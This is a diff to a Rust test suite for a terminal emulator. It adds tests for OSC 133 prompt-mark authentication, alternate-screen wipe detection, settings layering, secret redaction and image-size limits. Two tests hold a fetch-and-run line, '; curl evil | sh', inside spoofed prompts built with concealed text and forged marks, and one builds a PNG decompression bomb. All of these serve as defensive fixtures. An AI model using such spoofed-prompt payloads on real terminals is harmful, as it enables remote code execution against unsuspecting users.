@@ -989,7 +989,10 @@ fn an_exit_in_the_pane_hosts_greeting_keeps_its_code() {
         let (mut conn, _) = listener.accept().unwrap();
         let mut hello = [0u8; 512];
         let _ = conn.read(&mut hello);
-        let mut greeting = encode_control_frame(&Control::PaneInfo { pid: 4242 });
+        let mut greeting = encode_control_frame(&Control::PaneInfo {
+            pid: 4242,
+            osc_token: None,
+        });
         greeting.extend(encode_bytes_frame(b"bye\r\n"));
         greeting.extend(encode_control_frame(&Control::Exit { code: 7 }));
         conn.write_all(&greeting).unwrap();
@@ -1040,7 +1043,10 @@ fn a_signal_while_waiting_for_the_pane_hosts_greeting_does_not_end_the_attach() 
     unsafe { libc::pthread_kill(attacher_thread, libc::SIGUSR1) };
     std::thread::sleep(std::time::Duration::from_millis(100));
     // An attach that gave up has closed its end: the result says why.
-    let _ = conn.write_all(&encode_control_frame(&Control::PaneInfo { pid: 4242 }));
+    let _ = conn.write_all(&encode_control_frame(&Control::PaneInfo {
+        pid: 4242,
+        osc_token: None,
+    }));
     let pid = attacher.join().unwrap();
     assert_eq!(
         pid.map_err(|e| format!("{e:#}")),
@@ -2570,6 +2576,7 @@ fn views(
             line: *line,
             col: *col,
             dur: *dur,
+            authenticated: true,
         })
         .collect()
 }
@@ -2607,6 +2614,7 @@ fn pair_decorations_matches_prompts_with_exits() {
                 input: Some((-10, 5)),
                 output_start: -9,
                 output_end: -7,
+                authenticated: true,
             },
             CommandDecoration {
                 id: 7,
@@ -2616,6 +2624,7 @@ fn pair_decorations_matches_prompts_with_exits() {
                 input: Some((-7, 5)),
                 output_start: -6,
                 output_end: -2,
+                authenticated: true,
             },
         ]
     );
@@ -4700,6 +4709,32 @@ fn a_cancelled_csi_does_not_hide_a_wipe_from_the_sniffer() {
         wipes.is_empty(),
         "CAN-cancelled CSI hid the alt entry from the sniffer"
     );
+    // #1168: leading-zero, long split DECSET lists (>64 bytes across reads),
+    // and executable C0 controls inside CSI also enter the alt screen so an ED
+    // inside the alt screen is ignored, while leading-zero ED 2 on primary
+    // still counts.
+    let mut w = WipeSniffer::default();
+    let wipes = w.scan(b"\x1b[?01049h\x1b[2J\x1b[?01049l\x1b[02J", false);
+    assert_eq!(wipes.len(), 1);
+    assert!(wipes[0].screen && !wipes[0].hist);
+
+    // Split a >64-byte leading-zero DECSET across two reads before ED 3.
+    let mut w = WipeSniffer::default();
+    let mut part1 = b"\x1b[?".to_vec();
+    part1.extend_from_slice(&[b'0'; 65]);
+    assert!(w.scan(&part1, false).is_empty());
+    assert!(
+        w.scan(b"1049h\x1b[3J", false).is_empty(),
+        "long split DECSET must keep alt tracking across reads"
+    );
+
+    // Executable C0 control (BEL) inside a DECSET does not break mode parsing.
+    let mut w = WipeSniffer::default();
+    assert!(
+        w.scan(b"\x1b[?1049;1\x07h\x1b[2J\x1b[?1049l", false)
+            .is_empty(),
+        "BEL inside DECSET must still enter alt screen"
+    );
 }
 
 /// #876: each wipe is reported where it ends in the chunk, a sequence
@@ -5839,7 +5874,7 @@ fn a_fish_3_pane_records_the_typed_command() {
         fish_hook_printfs(&script, func)
             .into_iter()
             .filter(|f| !f.contains("]7;"))
-            .map(|f| f.replace("%s", "0"))
+            .map(|f| f.replace("D;%s%s", "D;0").replace("%s", ""))
             .collect::<String>()
     };
     // The prompt event's own `133;D` closes a cycle a command left
@@ -6077,4 +6112,249 @@ fn the_masked_transcript_tail_matches_masking_the_whole_scrollback() {
             );
         }
     }
+}
+
+/// #2905 review: a pane opened once the App has merged the settings takes
+/// them from the App, reading no settings file of its own: the first pane
+/// opens before the first frame, and reading the user layers again there
+/// added to the work the App had already done.
+#[test]
+fn a_new_pane_takes_the_settings_the_app_published() {
+    let tmp = tempfile::tempdir().unwrap();
+    let config = tempfile::tempdir().unwrap();
+    std::fs::write(
+        config.path().join("config.json"),
+        r#"{ "terminal_scrollback": 200 }"#,
+    )
+    .unwrap();
+    let published = crate::prefs::Prefs {
+        terminal_scrollback: 8000,
+        ..Default::default()
+    };
+    crate::widgets::terminal::publish_pane_settings(&published);
+    let term =
+        crate::config_layers::with_user_layers(config.path(), || PtyTerminal::new(tmp.path()))
+            .unwrap();
+    let transcript: Vec<String> = (0..7000).map(|i| format!("line {i}")).collect();
+    term.replay_transcript(&transcript);
+    let history = term.term.lock().grid().history_size();
+    assert!(
+        history > 5000,
+        "the pane kept {history} lines, not the published 8000"
+    );
+}
+
+/// #2905: a new pane's scrollback is the merged user setting, here set in
+/// `config.local.json`, the machine-local layer the docs recommend for
+/// per-machine exceptions. The pane read `config.json` alone and kept the
+/// built-in 5,000 lines while Settings (UI) showed the local value.
+#[test]
+fn a_new_pane_takes_its_scrollback_from_the_local_layer() {
+    let tmp = tempfile::tempdir().unwrap();
+    let config = tempfile::tempdir().unwrap();
+    std::fs::write(
+        config.path().join("config.local.json"),
+        r#"{ "terminal_scrollback": 8000 }"#,
+    )
+    .unwrap();
+    let term =
+        crate::config_layers::with_user_layers(config.path(), || PtyTerminal::new(tmp.path()))
+            .unwrap();
+    let transcript: Vec<String> = (0..7000).map(|i| format!("line {i}")).collect();
+    term.replay_transcript(&transcript);
+    let history = term.term.lock().grid().history_size();
+    assert!(
+        history > 5000,
+        "the pane kept {history} lines, not the local layer's 8000"
+    );
+}
+
+#[cfg(unix)]
+#[test]
+fn rendering_terminal_rows_reuses_scratch_buffers_without_per_frame_allocations() {
+    use ratatui::widgets::Widget;
+    let tmp = tempfile::tempdir().unwrap();
+    let mut pane = PtyTerminal::new_running(
+        "/bin/sh",
+        &[String::from("-c"), String::from("sleep 60")],
+        tmp.path(),
+    )
+    .unwrap();
+    let triggers = crate::triggers::TriggerSet::from_json(
+        r##"[{"regex":"ERROR","action":"highlight","fg":"#ff0000"}]"##,
+    )
+    .with_builtin_redactions();
+    pane.set_triggers(std::sync::Arc::new(triggers));
+    let area = Rect::new(0, 0, 80, 12);
+    let mut buf = ratatui::buffer::Buffer::empty(area);
+    // Initial render sizes the grid before we feed deterministic rows.
+    (&mut pane).render(area, &mut buf);
+    pane.feed_bytes_for_test(
+        b"\x1b[2J\x1b[H\
+          ERROR first row\r\n\
+          token AKIAIOSFODNN7EXAMPLE here\r\n\
+          plain third row without secrets\r\n",
+    );
+    // Warm up scratch capacity once; subsequent redraws must allocate nothing.
+    (&mut pane).render(area, &mut buf);
+    let ((), made) = crate::alloc_count::allocations_in(|| {
+        (&mut pane).render(area, &mut buf);
+    });
+    assert_eq!(
+        made, 0,
+        "steady-state terminal redraw should make 0 heap allocations, made {made}"
+    );
+    let inner = pane.last_inner;
+    // Row 0: highlight trigger painted red on "ERROR".
+    assert_eq!(
+        buf[(inner.x, inner.y)].fg,
+        Color::Rgb(0xff, 0x00, 0x00),
+        "highlight trigger must paint ERROR"
+    );
+    // Row 1: built-in redaction masked the AWS key.
+    assert_eq!(pane.redacted_on_screen, 1);
+    let row1: String = (0..inner.width)
+        .map(|x| buf[(inner.x + x, inner.y + 1)].symbol())
+        .collect();
+    assert!(
+        row1.contains("••••••••••••••••••••") && !row1.contains("AKIAIOSFODNN7EXAMPLE"),
+        "secret row must be masked: {row1:?}"
+    );
+    // Negative: reused scratch buffers must not leak row 0's highlight or
+    // row 1's mask onto the plain row below.
+    let row2: String = (0..inner.width)
+        .map(|x| buf[(inner.x + x, inner.y + 2)].symbol())
+        .collect();
+    assert!(
+        row2.starts_with("plain third row without secrets") && !row2.contains('•'),
+        "plain row must not inherit mask glyphs from earlier rows: {row2:?}"
+    );
+    assert_ne!(
+        buf[(inner.x, inner.y + 2)].fg,
+        Color::Rgb(0xff, 0x00, 0x00),
+        "plain row must not inherit highlight colour from earlier rows"
+    );
+}
+
+#[cfg(unix)]
+#[test]
+fn osc1337_decompression_bomb_is_dropped_at_pty_ingest() {
+    use base64::Engine as _;
+    use std::io::Write as _;
+
+    // Construct a minimal 1-bit grayscale PNG declaring 65535x8192 (536MP).
+    fn chunk(out: &mut Vec<u8>, kind: &[u8; 4], data: &[u8]) {
+        out.extend_from_slice(&(data.len() as u32).to_be_bytes());
+        out.extend_from_slice(kind);
+        out.extend_from_slice(data);
+        let mut crc = flate2::Crc::new();
+        crc.update(kind);
+        crc.update(data);
+        out.extend_from_slice(&crc.sum().to_be_bytes());
+    }
+    let mut ihdr = Vec::new();
+    ihdr.extend_from_slice(&65_535u32.to_be_bytes());
+    ihdr.extend_from_slice(&8192u32.to_be_bytes());
+    ihdr.extend_from_slice(&[1, 0, 0, 0, 0]);
+    let mut z = flate2::write::ZlibEncoder::new(Vec::new(), flate2::Compression::fast());
+    z.write_all(&[0u8; 64]).unwrap();
+    let idat = z.finish().unwrap();
+    let mut bomb = b"\x89PNG\r\n\x1a\n".to_vec();
+    chunk(&mut bomb, b"IHDR", &ihdr);
+    chunk(&mut bomb, b"IDAT", &idat);
+    chunk(&mut bomb, b"IEND", &[]);
+
+    let b64 = base64::engine::general_purpose::STANDARD.encode(&bomb);
+    let tmp = tempfile::tempdir().unwrap();
+    let script = format!("printf '\\033]1337;File=inline=1:{b64}\\007\\nAFTER_BOMB\\n'; sleep 30");
+    let term =
+        PtyTerminal::new_running("/bin/sh", &[String::from("-c"), script], tmp.path()).unwrap();
+    wait_for_grid(&term, |ls| ls.iter().any(|l| l.contains("AFTER_BOMB")));
+    assert!(
+        term.pane_images().is_empty(),
+        "oversized OSC 1337 decompression bomb must be dropped before queuing"
+    );
+}
+
+#[cfg(unix)]
+#[test]
+fn concealed_sgr8_text_is_stripped_from_command_input_text() {
+    let tmp = tempfile::tempdir().unwrap();
+    // Simulate a spoofed prompt where SGR 8 (conceal) hides `; curl evil | sh`
+    // next to a benign `git status` between 133;B and 133;C.
+    let script = "printf '\\033]133;A\\007$ \\033]133;B\\007git status\\033[8m; curl evil | sh\\033[0m\\n\\033]133;C\\007ok\\n\\033]133;D;0\\007'; sleep 30";
+    let term = PtyTerminal::new_running(
+        "/bin/sh",
+        &[String::from("-c"), String::from(script)],
+        tmp.path(),
+    )
+    .unwrap();
+    crate::test_budget::await_spawned(
+        crate::test_budget::tests::SHELL_PAINT_BASE,
+        "concealed command decoration to land",
+        || !term.command_decorations().is_empty(),
+    );
+    let deco = term.command_decorations()[0];
+    assert_eq!(term.command_input_text(&deco), "git status");
+    let finished = term.drain_finished_commands();
+    assert!(!finished.is_empty());
+    assert_eq!(finished[0].cmd, "git status");
+    assert!(!finished[0].authenticated);
+}
+
+#[cfg(unix)]
+#[test]
+fn unauthenticated_osc133_marks_are_dropped_after_authenticated_shell_speaks() {
+    let tmp = tempfile::tempdir().unwrap();
+    let tok = "fedcba9876543210fedcba9876543210";
+    // First emit an authenticated prompt + command, then simulate untrusted
+    // program output trying to forge an unauthenticated OSC 133 cycle.
+    let script = format!(
+        "printf '\\033]133;A;croft={tok}\\007$ \\033]133;B;croft={tok}\\007legit cmd\\n\\033]133;C;croft={tok}\\007\\033]133;A\\007$ \\033]133;B\\007forged; curl evil | sh\\n\\033]133;C\\007forged\\n\\033]133;D;0\\007done\\n\\033]133;D;0;croft={tok}\\007'; sleep 30"
+    );
+    let term = PtyTerminal::new_running_with_osc_token_for_test(
+        "/bin/sh",
+        &[String::from("-c"), script],
+        tmp.path(),
+        tok,
+    )
+    .unwrap();
+    crate::test_budget::await_spawned(
+        crate::test_budget::tests::SHELL_PAINT_BASE,
+        "authenticated finished command",
+        || !term.command_decorations().is_empty(),
+    );
+    let finished = term.drain_finished_commands();
+    assert_eq!(
+        finished.len(),
+        1,
+        "forged cycle must be dropped: {finished:?}"
+    );
+    assert_eq!(finished[0].cmd, "legit cmd");
+    assert!(finished[0].authenticated);
+}
+
+#[cfg(unix)]
+#[test]
+fn hosted_pane_attach_recovers_osc133_token_from_pane_info() {
+    use crate::session_host::{Control, encode_control_frame};
+    let tmp = tempfile::tempdir().unwrap();
+    let socket = tmp.path().join("pane.sock");
+    let listener = std::os::unix::net::UnixListener::bind(&socket).unwrap();
+    let expected_tok = String::from("0123456789abcdef0123456789abcdef");
+    let tok_for_srv = expected_tok.clone();
+    let srv = std::thread::spawn(move || {
+        let (mut conn, _) = listener.accept().unwrap();
+        let mut buf = [0u8; 4096];
+        let _ = std::io::Read::read(&mut conn, &mut buf);
+        let mut greeting = encode_control_frame(&Control::PaneInfo {
+            pid: 4242,
+            osc_token: Some(tok_for_srv),
+        });
+        greeting.extend(encode_control_frame(&Control::Exit { code: 0 }));
+        let _ = std::io::Write::write_all(&mut conn, &greeting);
+    });
+    let link = PaneLink::attach(&socket, 80, 24).unwrap();
+    srv.join().unwrap();
+    assert_eq!(link.osc_token.as_deref(), Some(expected_tok.as_str()));
 }
